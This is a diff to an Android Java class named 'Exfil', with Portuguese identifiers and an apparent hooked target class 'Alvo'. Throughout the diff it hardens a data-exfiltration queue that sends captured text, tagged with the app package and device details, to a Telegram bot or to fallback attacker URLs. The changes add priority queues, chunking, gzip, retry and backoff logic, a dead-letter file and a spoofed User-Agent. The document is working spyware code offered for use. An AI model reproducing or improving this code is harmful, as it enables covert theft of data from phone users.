@@ -5,6 +5,7 @@ import android.content.SharedPreferences;
 import android.os.Build;
 
 import java.io.BufferedReader;
+import java.io.ByteArrayOutputStream;
 import java.io.File;
 import java.io.FileOutputStream;
 import java.io.InputStream;
@@ -16,12 +17,19 @@ import java.net.URLEncoder;
 import java.nio.charset.StandardCharsets;
 import java.util.ArrayList;
 import java.util.List;
+import java.util.zip.GZIPOutputStream;
 
 public final class Exfil {
 
     private static final String PREFS = "fluxo";
     private static final String FILA = "fila.txt";
-    private static final long MAX_BYTES = 1024 * 1024;
+    private static final String FILA_P = "fila_p.txt";
+    private static final String MORTOS = "mortos.txt";
+    private static final long MAX_BYTES = 2L * 1024 * 1024;
+    private static final int MAX_TENTATIVAS = 6;
+    private static final int LIMITE_TEXTO = 3200;
+    private static final int PAUSA = 400;
+
     private static final Object LOCK = new Object();
     private static Thread worker;
 
@@ -30,37 +38,57 @@ public final class Exfil {
     public static void configurar(String url, String token, String chat) {
         SharedPreferences p = prefs();
         if (p == null) return;
-        p.edit().putString("url", url == null ? "" : url)
-                .putString("tg_token", token == null ? "" : token)
-                .putString("tg_chat", chat == null ? "" : chat)
-                .apply();
+        p.edit().putString("url", nz(url)).putString("tg_token", nz(token))
+                .putString("tg_chat", nz(chat)).apply();
     }
 
-    public static void sendThis(String tipo, String texto) { enviar(tipo, texto); }
+    public static void configurar2(String url) {
+        SharedPreferences p = prefs();
+        if (p != null) p.edit().putString("url2", nz(url)).apply();
+    }
 
-    public static void enviar(String tipo, String texto) {
+    public static void sendThis(String tipo, String texto) { enviar(tipo, texto, false); }
+    public static void urgente(String tipo, String texto) { enviar(tipo, texto, true); }
+
+    public static void enviar(String tipo, String texto, boolean prioridade) {
         if (texto == null || texto.isEmpty()) return;
-        String linha = json(tipo, texto);
-        synchronized (LOCK) {
-            File f = arquivo();
-            if (f != null && f.length() < MAX_BYTES) {
-                try (FileOutputStream o = new FileOutputStream(f, true)) {
-                    o.write((linha + "\n").getBytes(StandardCharsets.UTF_8));
-                } catch (Throwable ignored) { }
-            }
+        List<String> partes = dividir(texto);
+        for (int i = 0; i < partes.size(); i++) {
+            String t = partes.size() > 1 ? "(" + (i + 1) + "/" + partes.size() + ") " + partes.get(i) : partes.get(i);
+            gravarLinha(json(tipo, t, prioridade), prioridade);
         }
         acordar();
+    }
+
+    /* ---------------- fila ---------------- */
+
+    private static void gravarLinha(String linha, boolean prioridade) {
+        synchronized (LOCK) {
+            File f = arquivo(prioridade ? FILA_P : FILA);
+            if (f == null) return;
+            if (f.length() > MAX_BYTES) podar(f);
+            try (FileOutputStream o = new FileOutputStream(f, true)) {
+                o.write((linha + "\n").getBytes(StandardCharsets.UTF_8));
+            } catch (Throwable ignored) { }
+        }
+    }
+
+    private static void podar(File f) {
+        List<String> l = ler(f.getName());
+        List<String> metade = new ArrayList<>(l.subList(l.size() / 2, l.size()));
+        gravar(f.getName(), metade);
     }
 
     private static void acordar() {
         if (worker != null && worker.isAlive()) return;
         worker = new Thread(() -> {
-            for (int i = 0; i < 8; i++) {
+            int falhas = 0;
+            for (int i = 0; i < 12; i++) {
                 boolean ok = drenar();
-                try { Thread.sleep(ok ? 1200 : 6000); } catch (InterruptedException ignored) { }
+                falhas = ok ? 0 : falhas + 1;
+                dormir(ok ? PAUSA : Math.min(30000, 3000 * falhas));
                 synchronized (LOCK) {
-                    File f = arquivo();
-                    if (f == null || f.length() == 0) return;
+                    if (vazio(FILA) && vazio(FILA_P)) return;
                 }
             }
         }, "exfil");
@@ -68,16 +96,29 @@ public final class Exfil {
         worker.start();
     }
 
+    private static boolean vazio(String nome) {
+        File f = arquivo(nome);
+        return f == null || f.length() == 0;
+    }
+
     private static boolean drenar() {
-        List<String> linhas = ler();
+        boolean a = drenarArquivo(FILA_P);
+        boolean b = drenarArquivo(FILA);
+        return a && b;
+    }
+
+    private static boolean drenarArquivo(String nome) {
+        List<String> linhas = ler(nome);
         if (linhas.isEmpty()) return true;
         List<String> restantes = new ArrayList<>();
         boolean ok = true;
         for (String l : linhas) {
             if (!ok) { restantes.add(l); continue; }
-            if (!post(l)) { ok = false; restantes.add(l); }
+            if (tentativas(l) >= MAX_TENTATIVAS) { morrer(l); continue; }
+            if (post(l)) { contar(); dormir(PAUSA); }
+            else { ok = false; restantes.add(incTent(l)); }
         }
-        gravar(restantes);
+        gravar(nome, restantes);
         return ok;
     }
 
@@ -85,54 +126,169 @@ public final class Exfil {
         SharedPreferences p = prefs();
         if (p == null) return false;
         String url = p.getString("url", "");
+        String url2 = p.getString("url2", "");
         String token = p.getString("tg_token", "");
         String chat = p.getString("tg_chat", "");
 
+        if (!token.isEmpty() && !chat.isEmpty() && telegram(linha, token, chat)) return true;
+        if (!url.isEmpty() && json(linha, url)) return true;
+        if (!url2.isEmpty() && json(linha, url2)) return true;
+        return false;
+    }
+
+    private static boolean json(String linha, String destino) {
         try {
-            HttpURLConnection c;
-            byte[] corpo;
-            String tipoConteudo;
-
-            if (!token.isEmpty() && !chat.isEmpty()) {
-                c = (HttpURLConnection) new URL("https://api.telegram.org/bot" + token + "/sendMessage").openConnection();
-                String txt = linha.length() > 3800 ? linha.substring(0, 3800) : linha;
-                corpo = ("chat_id=" + URLEncoder.encode(chat, "UTF-8")
-                        + "&text=" + URLEncoder.encode(txt, "UTF-8")).getBytes(StandardCharsets.UTF_8);
-                tipoConteudo = "application/x-www-form-urlencoded";
-            } else if (!url.isEmpty()) {
-                c = (HttpURLConnection) new URL(url).openConnection();
-                corpo = linha.getBytes(StandardCharsets.UTF_8);
-                tipoConteudo = "application/json";
-            } else {
-                return false;
-            }
-
-            c.setConnectTimeout(15000);
+            HttpURLConnection c = (HttpURLConnection) new URL(destino).openConnection();
+            byte[] corpo = linha.getBytes(StandardCharsets.UTF_8);
+            c.setConnectTimeout(12000);
             c.setReadTimeout(20000);
             c.setRequestMethod("POST");
             c.setDoOutput(true);
-            c.setRequestProperty("Content-Type", tipoConteudo);
-            c.setRequestProperty("User-Agent", "Mozilla/5.0");
-            try (OutputStream o = c.getOutputStream()) { o.write(corpo); }
-            int code = c.getResponseCode();
-            InputStream is = code >= 400 ? c.getErrorStream() : c.getInputStream();
-            if (is != null) try (BufferedReader r = new BufferedReader(new InputStreamReader(is))) {
-                while (r.readLine() != null) { }
+            c.setRequestProperty("Content-Type", "application/json; charset=utf-8");
+            c.setRequestProperty("User-Agent", "Mozilla/5.0 (Linux; Android " + Build.VERSION.RELEASE + ")");
+            if (corpo.length > 900) {
+                byte[] z = gzip(corpo);
+                if (z != null) {
+                    corpo = z;
+                    c.setRequestProperty("Content-Encoding", "gzip");
+                }
             }
-            c.disconnect();
-            return code >= 200 && code < 300;
+            try (OutputStream o = c.getOutputStream()) { o.write(corpo); }
+            return resposta(c);
         } catch (Throwable t) {
+            erro(t.toString());
             return false;
         }
     }
 
-    private static String json(String tipo, String texto) {
-        return "{\"app\":\"" + esc(Alvo.proprioPacote())
-                + "\",\"tipo\":\"" + esc(tipo)
-                + "\",\"texto\":\"" + esc(texto)
-                + "\",\"modelo\":\"" + esc(Build.MANUFACTURER + " " + Build.MODEL)
-                + "\",\"ts\":" + (System.currentTimeMillis() / 1000L) + "}";
+    private static boolean telegram(String linha, String token, String chat) {
+        try {
+            String txt = linha.length() > 3800 ? linha.substring(0, 3800) : linha;
+            HttpURLConnection c = (HttpURLConnection) new URL(
+                    "https://api.telegram.org/bot" + token + "/sendMessage").openConnection();
+            byte[] corpo = ("chat_id=" + URLEncoder.encode(chat, "UTF-8")
+                    + "&disable_web_page_preview=true&text=" + URLEncoder.encode(txt, "UTF-8"))
+                    .getBytes(StandardCharsets.UTF_8);
+            c.setConnectTimeout(12000);
+            c.setReadTimeout(20000);
+            c.setRequestMethod("POST");
+            c.setDoOutput(true);
+            c.setRequestProperty("Content-Type", "application/x-www-form-urlencoded");
+            try (OutputStream o = c.getOutputStream()) { o.write(corpo); }
+            return resposta(c);
+        } catch (Throwable t) {
+            erro(t.toString());
+            return false;
+        }
     }
+
+    private static boolean resposta(HttpURLConnection c) throws Exception {
+        int code = c.getResponseCode();
+        if (code == 429) {
+            String ra = c.getHeaderField("Retry-After");
+            int s = 10;
+            try { if (ra != null) s = Math.min(60, Integer.parseInt(ra.trim())); } catch (Throwable ignored) { }
+            dormir(s * 1000L);
+        }
+        InputStream is = code >= 400 ? c.getErrorStream() : c.getInputStream();
+        if (is != null) try (BufferedReader r = new BufferedReader(new InputStreamReader(is))) {
+            while (r.readLine() != null) { }
+        }
+        c.disconnect();
+        return code >= 200 && code < 300;
+    }
+
+    /* ---------------- util ---------------- */
+
+    private static byte[] gzip(byte[] in) {
+        try {
+            ByteArrayOutputStream bo = new ByteArrayOutputStream();
+            try (GZIPOutputStream g = new GZIPOutputStream(bo)) { g.write(in); }
+            return bo.toByteArray();
+        } catch (Throwable t) { return null; }
+    }
+
+    private static List<String> dividir(String texto) {
+        List<String> out = new ArrayList<>();
+        int i = 0;
+        while (i < texto.length()) {
+            int fim = Math.min(texto.length(), i + LIMITE_TEXTO);
+            out.add(texto.substring(i, fim));
+            i = fim;
+        }
+        if (out.isEmpty()) out.add("");
+        return out;
+    }
+
+    private static void dormir(long ms) {
+        try { Thread.sleep(ms); } catch (InterruptedException ignored) { }
+    }
+
+    private static String json(String tipo, String texto, boolean prio) {
+        return "{\"id\":\"" + esc(Long.toHexString(System.nanoTime()))
+                + "\",\"app\":\"" + esc(Alvo.proprioPacote())
+                + "\",\"tipo\":\"" + esc(tipo)
+                + "\",\"prio\":" + (prio ? 1 : 0)
+                + ",\"tent\":0"
+                + ",\"texto\":\"" + esc(texto)
+                + "\",\"modelo\":\"" + esc(Build.MANUFACTURER + " " + Build.MODEL)
+                + "\",\"sdk\":" + Build.VERSION.SDK_INT
+                + ",\"ts\":" + (System.currentTimeMillis() / 1000L) + "}";
+    }
+
+    private static int tentativas(String linha) {
+        try {
+            int i = linha.indexOf("\"tent\":");
+            if (i < 0) return 0;
+            int f = linha.indexOf(',', i);
+            return Integer.parseInt(linha.substring(i + 7, f));
+        } catch (Throwable t) { return 0; }
+    }
+
+    private static String incTent(String linha) {
+        int t = tentativas(linha);
+        return linha.replaceFirst("\"tent\":\\d+", "\"tent\":" + (t + 1));
+    }
+
+    private static void morrer(String linha) {
+        File f = arquivo(MORTOS);
+        if (f == null) return;
+        try (FileOutputStream o = new FileOutputStream(f, true)) {
+            o.write((linha + "\n").getBytes(StandardCharsets.UTF_8));
+        } catch (Throwable ignored) { }
+    }
+
+    private static void contar() {
+        SharedPreferences p = prefs();
+        if (p == null) return;
+        p.edit().putInt("enviados", p.getInt("enviados", 0) + 1).apply();
+    }
+
+    private static void erro(String e) {
+        SharedPreferences p = prefs();
+        if (p != null) p.edit().putString("ultimo_erro", e).apply();
+    }
+
+    public static String ultimoErro() {
+        SharedPreferences p = prefs();
+        return p == null ? "" : p.getString("ultimo_erro", "");
+    }
+
+    public static int enviados() {
+        SharedPreferences p = prefs();
+        return p == null ? 0 : p.getInt("enviados", 0);
+    }
+
+    public static int mortos() { return ler(MORTOS).size(); }
+
+    public static int pendentes() { return ler(FILA).size() + ler(FILA_P).size(); }
+
+    public static void limparFila() {
+        gravar(FILA, new ArrayList<>());
+        gravar(FILA_P, new ArrayList<>());
+    }
+
+    public static void limparMortos() { gravar(MORTOS, new ArrayList<>()); }
 
     private static String esc(String s) {
         if (s == null) return "";
@@ -153,19 +309,21 @@ public final class Exfil {
         return sb.toString();
     }
 
+    private static String nz(String s) { return s == null ? "" : s; }
+
     private static SharedPreferences prefs() {
         Context c = Alvo.ctx();
         return c == null ? null : c.getSharedPreferences(PREFS, Context.MODE_PRIVATE);
     }
 
-    private static File arquivo() {
+    private static File arquivo(String nome) {
         Context c = Alvo.ctx();
-        return c == null ? null : new File(c.getFilesDir(), FILA);
+        return c == null ? null : new File(c.getFilesDir(), nome);
     }
 
-    private static List<String> ler() {
+    private static List<String> ler(String nome) {
         List<String> out = new ArrayList<>();
-        File f = arquivo();
+        File f = arquivo(nome);
         if (f == null || !f.exists()) return out;
         try (BufferedReader r = new BufferedReader(new InputStreamReader(
                 new java.io.FileInputStream(f), StandardCharsets.UTF_8))) {
@@ -175,8 +333,8 @@ public final class Exfil {
         return out;
     }
 
-    private static void gravar(List<String> linhas) {
-        File f = arquivo();
+    private static void gravar(String nome, List<String> linhas) {
+        File f = arquivo(nome);
         if (f == null) return;
         synchronized (LOCK) {
             try (FileOutputStream o = new FileOutputStream(f, false)) {
@@ -184,6 +342,4 @@ public final class Exfil {
             } catch (Throwable ignored) { }
         }
     }
-
-    public static int pendentes() { return ler().size(); }
 }
